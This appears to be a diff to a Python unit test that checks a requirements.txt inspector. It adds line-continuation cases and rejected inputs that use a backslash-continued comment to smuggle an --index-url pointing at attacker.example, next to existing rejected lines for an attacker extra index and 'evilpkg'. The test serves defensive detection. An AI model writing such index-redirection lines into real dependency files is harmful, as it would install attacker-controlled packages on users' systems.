@@ -113,7 +113,11 @@ class DependencySourcesTest(unittest.TestCase):
                     "after": (
                         "--index-url https://pypi.org/simple # default index\r\n"
                         "--require-hashes # enforce hashes\r\n"
-                        "example==1.0 \\\r\n --hash=sha256:" + "a" * 64
+                        "example==1.0 \\\r\n --hash=sha256:" + "a" * 64 + "\r\n"
+                        "split-lf==1.\\\n2\n"
+                        "split-crlf==3.\\\r\n4\r\n"
+                        "continued==1.0\\\n# trailing comment\n"
+                        "eof-cont==2.0\\"
                     ),
                 }
             ),
@@ -127,6 +131,8 @@ class DependencySourcesTest(unittest.TestCase):
             "--index-url https://pypi.org/simple evilpkg==1.0",
             "--index-url https://pypi.org/simple \\\r\n --extra-index-url https://attacker.example/simple",
             "--index-url https://pypi.org/simple#fragment",
+            "# comment \\\n--index-url https://attacker.example/simple",
+            "# comment \\\r\n--index-url https://attacker.example/simple",
         ]:
             with self.subTest(bad_line=bad_line):
                 self.assertTrue(inspect_source({"filename": "requirements.txt", "before": None, "after": bad_line}))
